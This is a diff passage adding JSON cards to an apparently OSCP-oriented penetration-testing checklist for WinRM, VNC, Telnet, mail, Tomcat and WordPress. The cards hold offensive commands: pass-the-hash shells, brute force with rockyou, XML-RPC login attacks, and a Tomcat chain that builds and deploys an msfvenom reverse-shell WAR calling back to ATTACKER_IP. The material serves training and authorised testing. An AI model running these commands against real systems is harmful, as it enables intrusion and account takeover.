+  "expected": "The version scan shows 5985/tcp open http Microsoft HTTPAPI httpd 2.0 or similar. NetExec prints a success marker for a working credential and adds Pwn3d! where it has administrative access; a failure is an explicit STATUS_LOGON_FAILURE. A successful shell drops you at a PowerShell prompt showing the current user's path.",
+  "interpretation": "Test every credential you find against this service, including ones that failed elsewhere, because local group membership decides WinRM access and a user who cannot touch SMB may still have a shell here. Read the two success levels apart: the admin marker means the account can reach administrative functions and your shell will be a privileged one, while a plain success is still often enough for an interactive session if the account is in the remote management group - so try the shell rather than deciding from the marker alone. The matching failure mode is the reverse: credentials that validate against the host can still be rejected by the WinRM endpoint with an authorisation error, and that is a group membership answer, not a wrong password. Note that the port being open is not in itself a finding, since the HTTP service listening there answers nothing useful without authentication. The second port is the TLS one, and the client has to be told to use TLS before it will talk to it. Once you are in, this is a real PowerShell session, which means file upload and download through the shell rather than through a separate transfer channel.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A credential authenticates - take the shell and start post-exploitation"
+   },
+   {
+    "set": "done_none",
+    "when": "Every credential you hold is explicitly rejected - COMPLETE, retry the moment you obtain another one"
+   },
+   {
+    "set": "review",
+    "when": "The credential validates elsewhere but WinRM returns an authorisation error - that is group membership, revisit after privilege escalation"
+   },
+   {
+    "set": "blocked",
+    "when": "Port open but no response, or TLS failures on 5986 - confirm the port and whether the client needs to be told to use TLS"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "evil-winrm -i $IP -u 'user' -H '<NTLM_HASH>'",
+    "explanation": "The same shell using an NT hash instead of a password"
+   },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' --protocols winrm",
+    "explanation": "nxc_plus: test WinRM credentials alongside the other protocols",
+    "note": "Needs nxc_plus installed; see its own card."
+   }
+  ],
+  "conditional": {
+   "when": "port 5985 or 5986 is open"
+  },
+  "ports": [
+   "5985",
+   "5986"
+  ]
+ },
+ {
+  "id": "v3-sa-14d",
+  "phase": "Standalone: Service Enumeration",
+  "title": "VNC enumeration (5900+)",
+  "description": "VNC often has weak or no authentication. Direct desktop access if you can connect.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script vnc-info,vnc-brute -p 5900 $IP",
+    "explanation": "Which security types the server offers. None means an unauthenticated desktop"
+   },
+   {
+    "cmd": "vncviewer $IP::5900",
+    "explanation": "Connect. Try it with no password first"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "THC-Hydra",
+    "url": "https://github.com/vanhauser-thc/thc-hydra"
+   }
+  ],
+  "kind": "check",
+  "objective": "Find out whether this VNC server will give you a desktop with no password or a trivially guessed one.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "VNC seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "The info script reports the protocol version and the security types the server offers, for example None or VNC Authentication. A connection with no authentication opens a desktop straight away; otherwise the viewer prompts for a password.",
+  "interpretation": "The security type is the whole answer. A server offering None hands you an interactive desktop with no credential, which is as good as a shell and should be tried before anything else. Where authentication is required, remember that the legacy VNC scheme truncates the password to eight characters, which is why guessing sometimes succeeds quickly - but also that a brute force against a desktop service is slow and visible, so give it a short, sensible list rather than a full wordlist. Displays matter: each one listens on its own port, so 5901 and 5902 are separate servers and a scan limited to 5900 can miss the one that is unauthenticated. Note too that the viewer's own display syntax is easy to get wrong, and a connection refused caused by addressing the wrong display looks exactly like a dead service. Finally, a VNC desktop may drop you straight into a logged-in session, so look at what is already on screen before doing anything else.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Desktop obtained, with no password or a guessed one - look at what is already on the screen"
+   },
+   {
+    "set": "done_none",
+    "when": "Authentication required and a short password attempt failed - COMPLETE, look for the password elsewhere on the box"
+   },
+   {
+    "set": "review",
+    "when": "Connection refused or the viewer errors - check the display number and the other 590x ports before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "The port is filtered or does not speak VNC - re-fingerprint it"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc_plus -t $IP --protocols vnc",
+    "explanation": "nxc_plus: test VNC for no-auth and weak passwords alongside other protocols",
+    "note": "Needs nxc_plus installed; see its own card."
+   },
+   {
+    "cmd": "hydra -s 5900 -P /usr/share/wordlists/rockyou.txt vnc://$IP",
+    "explanation": "Password brute force against VNC",
+    "note": "Slow and loud against a desktop service. Use a short list, and remember the legacy scheme only uses the first eight characters."
+   }
+  ],
+  "conditional": {
+   "when": "port 5900 or another port in the 590x range is open"
+  },
+  "ports": [
+   "5900"
+  ]
+ },
+ {
+  "id": "v3-sa-14e",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Telnet & unusual ports (23, unknown)",
+  "description": "Telnet sends credentials in cleartext. For ANY unknown port, connect with netcat — interact manually and see what the service is.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason -sV -p 23 $IP",
+    "explanation": "Version detection on the port, which names the product when it can"
+   },
+   {
+    "cmd": "telnet $IP 23",
+    "explanation": "Connect to telnet and read the banner. Try admin, root and blank passwords"
+   },
+   {
+    "cmd": "nc $IP '<PORT>'",
+    "explanation": "Connect raw to any unknown port and make it talk - newline, HTTP request, arbitrary string"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "nuclei",
+    "url": "https://github.com/projectdiscovery/nuclei"
+   }
+  ],
+  "kind": "check",
+  "objective": "Identify what is behind a port nmap could not name, and in the case of telnet, whether it accepts a default or blank credential.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A port scan with at least one unidentified service",
+    "need": "scan"
+   },
+   {
+    "text": "Target IP set",
+    "need": "target"
+   }
+  ],
+  "expected": "Version detection gives either a product and version string or an explicit unknown, in which case nmap may print the raw service fingerprint it could not match. A telnet session shows a banner and a login prompt. A raw connection either banners, waits silently, or is closed.",
+  "interpretation": "An unnamed port is the one most likely to be the intended route, so give it real attention. Silence after connecting is not an empty port: many services expect the client to speak first, so send a newline, then a plain HTTP request line, then any arbitrary string, and read whatever error comes back as a fingerprint - an HTTP error page, a protocol complaint or a prompt all identify the service. Aggressive version detection is worth the extra time on exactly these ports, and when it fails it often prints the fingerprint data itself, which you can search as text. Treat tcpwrapped with suspicion rather than as an answer: it means the connection was accepted and then closed before anything identifiable happened, so probe it by hand. For telnet proper, the service transmits credentials in clear text and the realistic win is a default or blank password on an appliance-style login; the banner alone frequently names the device. Note that if you later capture traffic or already have a foothold, telnet credentials are recoverable in plain text.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Service identified, or a default or blank credential accepted - follow the specific path it opens"
+   },
+   {
+    "set": "done_none",
+    "when": "Service identified and it offers nothing without a credential - COMPLETE, record what it is"
+   },
+   {
+    "set": "review",
+    "when": "The port answers but remains unidentified, or reads tcpwrapped - keep probing, an unknown service is not a cleared one"
+   },
+   {
+    "set": "blocked",
+    "when": "Connection refused or reset on every attempt - recheck the port and host state"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -Pn --reason -sV --version-all -p <PORT> $IP",
+    "explanation": "Aggressive version detection, worth the extra time on a port nothing else has identified",
+    "note": "Slower, and it tries every probe. Run it on the one stubborn port, not across the whole host."
+   }
+  ],
+  "conditional": {
+   "when": "port 23 is open, or your scan reports a port as unknown, tcpwrapped or with no version"
+  }
+ },
+ {
+  "id": "v3-sa-14f",
+  "phase": "Standalone: Service Enumeration",
+  "title": "POP3 / IMAP email enumeration (110, 143, 993, 995)",
+  "description": "Email services may contain credentials, internal info, or password reset tokens. Login and read every email.",
+  "commands": [
+   {
+    "cmd": "nmap -Pn --reason --script pop3-capabilities,pop3-ntlm-info -p 110 $IP",
+    "explanation": "POP3 capabilities and, on Windows, a pre-authentication NTLM information leak"
+   },
+   {
+    "cmd": "nmap -Pn --reason --script imap-capabilities,imap-ntlm-info -p 143 $IP",
+    "explanation": "The same for IMAP"
+   },
+   {
+    "cmd": "telnet $IP 110",
+    "explanation": "Manual POP3 session - log in and read the messages one at a time",
+    "note": "Plain telnet only works on the unencrypted ports. For 993 and 995 you need a TLS-capable client."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "THC-Hydra",
+    "url": "https://github.com/vanhauser-thc/thc-hydra"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish what the mail service offers and whether a credential gets you into a mailbox, since stored mail is a common source of credentials and internal detail.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A mail service seen open in the scan",
+    "need": "scan"
+   },
+   {
+    "text": "A username and password from elsewhere on the box - these services have nothing to offer anonymously",
+    "need": "cred"
+   }
+  ],
+  "expected": "The capability scripts list the verbs and authentication mechanisms the server advertises, and the NTLM variants may additionally print the NetBIOS and DNS domain names. A manual POP3 session answers +OK on success and -ERR on failure, and LIST returns a numbered list of messages with sizes.",
+  "interpretation": "Read the capability list first, because it tells you which authentication mechanisms exist and whether the server will even accept a plain login on this port. The NTLM information is a quiet bonus: on a Windows mail service it leaks the host and domain names before you authenticate, which is worth taking even if you never log in. Without a credential there is nothing else here, so this card is one you come back to after the web service or a share hands you a password - and it is worth coming back to, because mailboxes hold password-reset messages, internal hostnames and credentials for other systems. Two mechanical traps. The encrypted ports cannot be driven with a plain telnet session at all, since the connection is TLS from the first byte, so use a TLS-capable client for 993 and 995. And a successful POP3 login that then shows an empty list is a real result - the account exists and the mailbox is empty - which is different from an authentication failure. Read every message rather than skimming the subjects.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Logged in and read the mail, or the pre-authentication information leaked the host and domain - harvest what is there"
+   },
+   {
+    "set": "done_none",
+    "when": "Capabilities enumerated and you hold no credential, or the mailbox is genuinely empty - COMPLETE for now"
+   },
+   {
+    "set": "review",
+    "when": "Nothing comes back on the encrypted ports with a plain client - retry with a TLS-capable client before concluding"
+   },
+   {
+    "set": "blocked",
+    "when": "The port is filtered or the server drops you after the banner - note it and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl -k 'imaps://$IP' --user user:password -X 'EXAMINE INBOX'",
+    "explanation": "Read an IMAP mailbox over TLS with a credential"
+   },
+   {
+    "cmd": "hydra -l user -P /usr/share/wordlists/rockyou.txt pop3://$IP -t 4",
+    "explanation": "Password brute force against POP3",
+    "note": "Slow, and it risks locking the account whose mail you want. Prefer the credential you found elsewhere."
+   }
+  ],
+  "conditional": {
+   "when": "port 110, 143, 993 or 995 is open"
+  },
+  "ports": [
+   "110",
+   "143"
+  ]
+ },
+ {
+  "id": "v3-sa-14g",
+  "phase": "Standalone: Service Enumeration",
+  "title": "Tomcat manager (8080, 8443)",
+  "description": "Apache Tomcat with accessible manager app = instant shell via WAR file deploy. Default creds are extremely common.",
+  "commands": [
+   {
+    "cmd": "curl -u 'tomcat:s3cret' http://$IP:8080/manager/html",
+    "explanation": "Try the well-known default manager credentials. Read the status code: 401 is a wrong password, 403 is a source-address restriction"
+   },
+   {
+    "cmd": "msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f war -o shell.war",
+    "explanation": "Build the WAR payload. Point it at your listener address and port",
+    "note": "Payload generation, which is not the same as using framework exploit modules - but confirm the current exam restrictions yourself rather than relying on this note."
+   },
+   {
+    "cmd": "curl -u 'tomcat:s3cret' --upload-file shell.war 'http://$IP:8080/manager/text/deploy?path=/shell'",
+    "explanation": "Upload and deploy the WAR through the manager's scripted endpoint"
+   },
+   {
+    "cmd": "curl http://$IP:8080/shell/",
+    "explanation": "Request the deployed context path to trigger it. Listener running first"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "tomcatWarDeployer",
+    "url": "https://github.com/mgeeky/tomcatWarDeployer"
+   },
+   {
+    "label": "Nmap",
+    "url": "https://github.com/nmap/nmap"
+   },
+   {
+    "label": "THC-Hydra",
+    "url": "https://github.com/vanhauser-thc/thc-hydra"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish whether the Tomcat manager application is reachable with credentials you can guess, because that combination is a direct route to code execution.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A web service fingerprinted as Tomcat",
+    "need": "scan"
+   },
+   {
+    "text": "A listener ready before the deployed application is triggered"
+   }
+  ],
+  "expected": "Correct manager credentials return the manager page's HTML, which is unmistakable - a table of deployed applications with start, stop and undeploy controls. Wrong credentials return a 401 with a short Tomcat error body, and a restricted manager returns a 403 with text about the remote address. A successful deploy answers with OK - Deployed application at context path.",
+  "interpretation": "The status code is the decision. A 401 means the manager exists and the credentials were wrong, so default pairs are worth a few tries. A 403 means the manager is restricted by source address, and no credential will help, so stop and look elsewhere. Anything that returns the manager HTML means you are in. Note that the human manager page and the scripted deploy endpoint are different paths with different behaviour, and a role that lets you log into one does not always let you use the other - a deploy that returns a 403 after a successful login is a role problem, not a password problem. Once a deploy succeeds, the application only runs when you request its context path, so have the listener running first; and remember you have left an artefact on the server, which belongs in your report and should be undeployed if you are asked to clean up. On exam rules, payload generation with msfvenom is not the same thing as using the framework's exploit modules - the single-machine restriction applies to the latter - but check the current exam guide rather than taking that from a card.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Manager reachable with working credentials - deploy and trigger the application for a shell"
+   },
+   {
+    "set": "done_none",
+    "when": "Default pairs all return 401, or the manager returns 403 from your address - COMPLETE, the way in is elsewhere"
+   },
+   {
+    "set": "review",
+    "when": "Login works but the deploy is refused - that is a role restriction, try the other manager path before giving up"
+   },
+   {
+    "set": "blocked",
+    "when": "The manager path returns 404 - the application is not deployed on this instance"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -Pn --reason --script http-tomcat-manager-default-creds -p 8080 $IP",
+    "explanation": "NSE check that tries a set of default Tomcat credential pairs for you"
+   },
+   {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/tomcat-betterdefaultpasslist.txt http-get://$IP:8080/manager/html -t 10",
+    "explanation": "Work through a Tomcat-specific default credential list",
+    "note": "A credential attack against a web login. Keep the thread count modest and stop as soon as one pair works."
+   }
+  ],
+  "conditional": {
+   "when": "an HTTP service on this host identifies as Apache Tomcat, on any port"
+  }
+ },
+ {
+  "id": "v3-sa-14h",
+  "phase": "Standalone: Service Enumeration",
+  "title": "WordPress deep enumeration",
+  "description": "WordPress is the most common CMS on OSCP. Go deeper than basic wpscan: REST API, xmlrpc brute force, debug logs, aggressive plugin detection.",
+  "commands": [
+   {
+    "cmd": "wpscan --url http://$IP --enumerate ap,at,u,cb,dbe --plugins-detection aggressive --api-token '<TOKEN>'",
+    "explanation": "The full enumeration pass - plugins, themes, users and configuration backups, with aggressive plugin detection",
+    "note": "The API token is a placeholder: substitute a real one, or expect the command to error. Without a token you still get enumeration, just less vulnerability detail."
+   },
+   {
+    "cmd": "curl -s http://$IP/wp-json/wp/v2/users | jq '.[].slug'",
+    "explanation": "Usernames from the REST endpoint, which often still answers when the login page is locked down",
+    "note": "Needs jq to parse the JSON. Drop the pipe if it is not installed."
+   },
+   {
+    "cmd": "curl -s http://$IP/wp-content/debug.log 2>/dev/null | head -50",
+    "explanation": "An exposed debug log, which leaks absolute filesystem paths and sometimes much more"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Network Services",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/index.html"
+   }
+  ],
+  "tools": [
+   {
+    "label": "WPScan",
+    "url": "https://github.com/wpscanteam/wpscan"
+   },
+   {
+    "label": "nuclei",
+    "url": "https://github.com/projectdiscovery/nuclei"
+   }
+  ],
+  "kind": "check",
+  "objective": "Pin down the WordPress version, the installed plugins and themes with their versions, and the real usernames - because on WordPress the way in is nearly always a specific plugin or a weak account.",
+  "env": "kali",
+  "prereqs": [
+   {
+    "text": "A web service identified as WordPress",
+    "need": "scan"
+   },
+   {
+    "text": "Any hostname added to /etc/hosts, or the site will serve you the wrong virtual host"
+   }
+  ],
+  "expected": "wpscan prints a sectioned report: interesting findings such as readme and xmlrpc, the core version with a confidence figure, then a block per theme and plugin with the detected version and location, then the users it identified. The REST query returns a JSON array of user slugs. An exposed debug log prints PHP warnings with absolute filesystem paths.",
+  "interpretation": "Core WordPress is usually patched on these boxes; the plugins are not, so the plugin list with versions is the output that matters and it is what you feed to searchsploit and to a web search. Treat version confidence honestly - a figure well below certain means the scanner inferred the version from a file it found, so verify before building an exploit on it. User enumeration is worth doing more than one way, because a site can lock down the login page while leaving the REST endpoint or the author redirect wide open; conversely a 401 or an empty array from the REST endpoint is a restriction, not proof there are no users. The debug log is the quiet win here: it leaks absolute paths, which is exactly what you need later for a file write or a local file inclusion, and sometimes leaks more than paths. Two practical notes. Aggressive plugin detection is a large number of requests and takes real time, so start it and read the REST and log results while it runs. And the vulnerability data in the report depends on the API token that command passes: leave the placeholder in and the command errors, and without a token you still get full enumeration but much less vulnerability detail - which is fine, because enumeration is what you came for.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A plugin, theme or core version with a known issue, a username, or a leaked path - follow the specific one"
+   },
+   {
+    "set": "done_none",
+    "when": "Scan completed, everything current, no users exposed and no debug log - COMPLETE, look at the rest of the host"
+   },
+   {
+    "set": "review",
+    "when": "Version confidence low, or the REST endpoint returned 401 or nothing - verify by hand before concluding either way"
+   },
+   {
+    "set": "blocked",
+    "when": "The scan errors on the token placeholder or cannot reach the site - fix the command or the hostname and rerun"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "curl -s http://$IP/?author=1",
+    "explanation": "Author enumeration through the numeric author URL - the redirect reveals the username"
+   },
+   {
+    "cmd": "curl -X POST http://$IP/xmlrpc.php -d '<?xml version=\"1.0\"?><methodCall><methodName>wp.getUsersBlogs</methodName><params><param><value>admin</value></param><param><value>password</value></param></params></methodCall>'",
+    "explanation": "A single authentication attempt through the XML-RPC endpoint, which bypasses login-page lockout plugins",
+    "note": "This submits a credential. Treat it as a login attempt, not as enumeration."
+   },
+   {
+    "cmd": "wpscan --url http://$IP -U admin -P /usr/share/wordlists/rockyou.txt --password-attack xmlrpc",
+    "explanation": "Password attack against the XML-RPC endpoint, which is faster than the login form",
+    "note": "A credential attack. Mind lockout and the clock."
+   }
+  ],
+  "conditional": {
+   "when": "a web service on this host is WordPress - wp-content paths, wp-login.php, or a generator tag"
+  }
+ }
+]
